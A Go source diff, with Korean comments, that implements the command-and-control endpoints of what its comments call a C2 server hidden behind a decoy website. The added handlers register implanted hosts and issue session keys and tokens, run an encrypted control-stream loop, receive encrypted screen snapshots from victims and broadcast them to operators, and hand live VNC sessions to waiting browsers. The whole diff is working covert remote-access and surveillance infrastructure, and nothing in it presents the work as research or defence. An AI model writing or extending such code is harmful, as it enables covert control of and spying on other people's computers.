@@ -7,6 +7,8 @@ import (
 	"crypto/tls"
 	"crypto/x509"
 	"crypto/x509/pkix"
+	"encoding/base64"
+	"io"
 	"io/fs"
 	"math/big"
 	"net"
@@ -95,19 +97,158 @@ func newH3Server(h http.Handler, cert tls.Certificate, mask protocol.Mask) *http
 	}
 }
 
-// h3Handler: decoy 사이트 + C2 엔드포인트 스텁.
-// Task 6이 아래 4개 501 스텁을 실제 C2 핸들러(register/stream/snapshot/live)로 교체한다.
+// h3Handler: decoy 사이트 + C2 엔드포인트 (스펙 §8.3~§8.4).
 func (s *server) h3Handler() http.Handler {
 	mux := http.NewServeMux()
 	serveDecoy(mux)
-	stub := func(w http.ResponseWriter, r *http.Request) {
-		http.Error(w, "not implemented", http.StatusNotImplemented)
-	}
-	mux.HandleFunc("/v1/register", stub)
-	mux.HandleFunc("/v1/stream", stub)
-	mux.HandleFunc("/v1/snapshot", stub)
-	mux.HandleFunc("/v1/live", stub)
+	mux.HandleFunc("/v1/register", s.handleRegister)
+	mux.HandleFunc("/v1/stream", s.handleStream)
+	mux.HandleFunc("/v1/snapshot", s.handleSnapshot)
+	mux.HandleFunc("/v1/live", s.handleLive)
 	return mux
+}
+
+// bearer: Authorization 헤더에서 Bearer 토큰을 추출한다. 없거나 형식이 다르면 "".
+func bearer(r *http.Request) string {
+	const prefix = "Bearer "
+	a := r.Header.Get("Authorization")
+	if len(a) > len(prefix) && strings.EqualFold(a[:len(prefix)], prefix) {
+		return a[len(prefix):]
+	}
+	return ""
+}
+
+// handleRegister: base 키로 reg를 복호해 세션을 생성/재사용하고 skey(세션키·토큰)를 반환한다 (스펙 §8.4).
+func (s *server) handleRegister(w http.ResponseWriter, r *http.Request) {
+	if r.Method != http.MethodPost {
+		http.Error(w, "method not allowed", http.StatusBadRequest)
+		return
+	}
+	body, err := io.ReadAll(io.LimitReader(r.Body, protocol.MaxFrameBytes))
+	if err != nil {
+		http.Error(w, "read body", http.StatusBadRequest)
+		return
+	}
+	raw, err := s.base.Open(body)
+	if err != nil {
+		http.Error(w, "bad body", http.StatusBadRequest)
+		return
+	}
+	var m protocol.Msg
+	if err := m.Decode(raw); err != nil || m.T != protocol.TReg {
+		http.Error(w, "bad reg", http.StatusBadRequest)
+		return
+	}
+	ss, err := s.addSess(m.Host, r.RemoteAddr)
+	if err != nil {
+		http.Error(w, "session", http.StatusInternalServerError)
+		return
+	}
+	s.pushMachines()
+	// 재등록과의 경합을 피하려고 응답 필드를 s.mu 아래에서 1회 캡처한다.
+	s.mu.Lock()
+	sid, key, tok := ss.sid, ss.key, ss.tok
+	s.mu.Unlock()
+	sk := &protocol.Msg{T: protocol.TSKey, SID: sidHex(sid), K: base64.StdEncoding.EncodeToString(key), Tok: tok}
+	plain, err := sk.Encode()
+	if err != nil {
+		http.Error(w, "encode", http.StatusInternalServerError)
+		return
+	}
+	ct, err := s.base.Seal(plain)
+	if err != nil {
+		http.Error(w, "seal", http.StatusInternalServerError)
+		return
+	}
+	w.Header().Set("Content-Type", "application/octet-stream")
+	_, _ = w.Write(ct)
+}
+
+// handleStream: 제어 스트림. 하이재킹 후 프레임 루프 (스펙 §8.3).
+func (s *server) handleStream(w http.ResponseWriter, r *http.Request) {
+	ss := s.byToken(bearer(r))
+	if ss == nil {
+		w.WriteHeader(http.StatusUnauthorized)
+		return
+	}
+	hs, ok := w.(http3.HTTPStreamer)
+	if !ok {
+		w.WriteHeader(http.StatusInternalServerError)
+		return
+	}
+	st := hs.HTTPStream() // 응답 헤더 200 전송 + 스트림 소유권 획득
+	// 세션키는 재등록 시 교체되므로 스트림 수명 동안 고정해 캡처한다 (s.mu 아래 1회 읽기).
+	s.mu.Lock()
+	ciph := ss.cipher
+	s.mu.Unlock()
+	wr := &h3Writer{w: st, ciph: ciph, pad: s.mask.Pad, alive: true}
+	s.attachCtl(ss, wr)
+	defer s.detachCtl(ss, wr)
+	defer st.Close()
+	for {
+		m, err := protocol.ReadMsg(st, ciph)
+		if err != nil {
+			return
+		}
+		s.touch(ss)
+		switch m.T {
+		case protocol.TRes:
+			s.broadcast(m)
+		case protocol.TEvt:
+			s.pushEvt(m)
+		case protocol.TBeat:
+			_ = wr.send(&protocol.Msg{T: protocol.TBeat, SID: m.SID})
+		}
+	}
+}
+
+// handleSnapshot: 인증된 스냅샷(JPEG)을 복호해 모든 ws 노드에 frame으로 브로드캐스트한다 (스펙 §8.4).
+func (s *server) handleSnapshot(w http.ResponseWriter, r *http.Request) {
+	ss := s.byToken(bearer(r))
+	if ss == nil {
+		w.WriteHeader(http.StatusUnauthorized)
+		return
+	}
+	// 세션키·sid를 s.mu 아래에서 1회 캡처 (재등록 경합 방지).
+	s.mu.Lock()
+	ciph, sid := ss.cipher, ss.sid
+	s.mu.Unlock()
+	body, err := io.ReadAll(io.LimitReader(r.Body, protocol.MaxFrameBytes))
+	if err != nil {
+		http.Error(w, "read body", http.StatusBadRequest)
+		return
+	}
+	jpg, err := ciph.Open(body)
+	if err != nil {
+		http.Error(w, "bad body", http.StatusBadRequest)
+		return
+	}
+	s.touch(ss)
+	for _, w := range s.wsl() {
+		w.send(&wsOut{T: "frame", SID: sidHex(sid), J: base64.StdEncoding.EncodeToString(jpg)})
+	}
+	w.WriteHeader(http.StatusNoContent)
+}
+
+// handleLive: kind=1(VNC) 스트림을 대기 중인 브라우저에 넘긴다 (스펙 §8.4).
+func (s *server) handleLive(w http.ResponseWriter, r *http.Request) {
+	ss := s.byToken(bearer(r))
+	if ss == nil {
+		w.WriteHeader(http.StatusUnauthorized)
+		return
+	}
+	hs, ok := w.(http3.HTTPStreamer)
+	if !ok {
+		w.WriteHeader(http.StatusInternalServerError)
+		return
+	}
+	st := hs.HTTPStream()
+	s.touch(ss)
+	if !s.attachVNC(ss.sid, st) {
+		_ = st.Close() // 대기자가 없으면 스트림 종료
+		return
+	}
+	// 성공 시 bridge(vnc.go)가 양쪽을 소유하므로 여기서 닫지 않는다.
 }
 
 // frontDefault: 첫 비루프백 IPv4를 프런트 도메인으로 유도 (스펙 §8.1, D3).
